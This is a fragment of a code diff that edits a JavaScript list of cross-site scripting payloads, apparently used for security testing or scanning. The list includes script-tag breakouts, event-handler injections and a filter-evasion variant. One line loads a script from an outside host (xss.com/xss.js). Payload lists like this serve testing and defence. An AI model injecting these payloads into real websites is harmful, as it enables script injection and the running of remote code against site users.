@@ -164,7 +164,7 @@ const XSS_PAYLOADS = [
     "' onmouseenter=alert('XSS')>", "' onmouseenter=alert(1)>", "' onmousemove=alert('XSS')>",
     "\"><script>alert('XSS')</script>", "\"><script>alert(1)</script>", "\"><img src=x onerror=alert('XSS')>",
     "'><script>alert('XSS')</script>", "'><script>alert(1)</script>", "'><img src=x onerror=alert('XSS')>",
-    "\"><svg onload=alert('XSS')>", "\"><svg onload=alert(1)>", "'><svg onload=alert('XSS')>",
+    "\"><svg onload=alert('XSS')>", "\"><svg onload=alert(1)>", "'><svg onload=alert(1)>",
     "</script><script>alert('XSS')</script>", "</script><script>alert(1)</script>",
     "<scr ipt>alert('XSS')</scr ipt>", "<scr ipt>alert(1)</scr ipt>",
     "<script/xss src=\"http://xss.com/xss.js\"></script>",
